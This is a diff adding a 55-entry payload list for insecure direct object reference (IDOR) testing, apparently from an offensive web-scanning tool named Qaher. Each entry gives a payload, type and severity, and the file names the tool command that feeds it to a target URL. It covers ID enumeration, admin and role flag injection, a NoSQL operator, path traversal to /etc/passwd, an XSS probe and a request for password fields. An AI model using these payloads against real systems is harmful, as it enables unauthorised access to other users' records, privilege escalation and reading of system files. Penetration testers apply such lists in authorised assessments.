@@ -1,0 +1,77 @@
+# ======================================================
+# IDOR Payloads - Insecure Direct Object Reference Library
+# Description: Numeric IDs, UUIDs, Base64, incremental, wildcards, JSON injection
+# Count: 55 payloads
+# Usage: qaher -target URL -payload payloads/idor.txt -type idor
+# Author: Qaher (قاهر) - Al-Wahsh-Lab | Palestine
+# ======================================================
+# Format: payload|type|pattern|severity
+
+# ========== Numeric IDs (15) ==========
+id=1|numeric|basic|high
+id=2|numeric|increment|high
+id=100|numeric|triple_digit|high
+id=9999|numeric|four_digit|high
+id=99999|numeric|five_digit|high
+id=999999|numeric|six_digit|high
+id=9999999|numeric|seven_digit|high
+id=99999999|numeric|eight_digit|high
+id=0|numeric|zero|high
+id=-1|numeric|negative|high
+id=-100|numeric|negative_large|high
+id=1.0|numeric|float|medium
+id=1.1|numeric|decimal|medium
+id=1%00|numeric|null_byte|medium
+id=1%20|numeric|space_suffix|low
+
+# ========== UUIDs (10) ==========
+id=00000000-0000-0000-0000-000000000000|uuid|all_zero|high
+id=00000000-0000-0000-0000-000000000001|uuid|zero_increment|high
+id=ffffffff-ffff-ffff-ffff-ffffffffffff|uuid|all_f|high
+id=aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa|uuid|all_a|high
+id=11111111-1111-1111-1111-111111111111|uuid|all_one|high
+id=00000000-0000-0000-0000-000000000000&email=admin@target.com|uuid_with_email|auth_exfil|critical
+id=00000000-0000-0000-0000-000000000000&role=admin|uuid_with_role|role_escalation|critical
+id=00000000-0000-0000-0000-000000000000&admin=true|uuid_with_admin|admin_flag|critical
+id[]=00000000-0000-0000-0000-000000000000|uuid|array_wrap|high
+id[]=00000000-0000-0000-0000-000000000000&id[]=11111111-1111-1111-1111-111111111111|uuid|array_multi|high
+
+# ========== Base64 IDs (5) ==========
+id=Mg==|base64|b64_2|high
+id=Mw==|base64|b64_3|high
+id=MTAw|base64|b64_100|high
+id=YWRtaW4=|base64|b64_admin|high
+id=dXNlcg==|base64|b64_user|medium
+
+# ========== Incremental / Sequential (10) ==========
+user=user1|sequential|user1|high
+user=user2|sequential|user2|high
+user=user3|sequential|user3|high
+user=user100|sequential|user100|high
+user=admin|sequential|admin|critical
+user=administrator|sequential|administrator|critical
+user=root|sequential|root|critical
+user=superadmin|sequential|superadmin|critical
+user=test|sequential|test|high
+user=guest|sequential|guest|medium
+
+# ========== Wildcards (5) ==========
+user=*|wildcard|asterisk|critical
+id=%00|wildcard|null_terminator|high
+id=_|wildcard|underscore|medium
+id=%25|wildcard|percent_encode|high
+user=%|wildcard|percent_like|high
+
+# ========== JSON Injection (5) ==========
+{"id":1}|json_injection|numeric_json|high
+{"user_id":"admin"}|json_injection|admin_json|critical
+{"id":1,"admin":true}|json_injection|admin_flag_json|critical
+{"id":1,"role":"admin"}|json_injection|role_json|critical
+{"id":1,"$gt":0}|json_injection|nosql_gt|critical
+
+# ========== Additional (5) ==========
+id[0]=1&id[1]=2|array_injection|php_array|high
+id=1&id=2&id=3|multi_param|param_repeat|high
+id=/../../etc/passwd|path_injection|lfi_mix|critical
+id=javascript:alert(1)|js_injection|xss_mix|high
+id=1&fields=id,email,password,role,admin|field_enumerate|field_enum|high
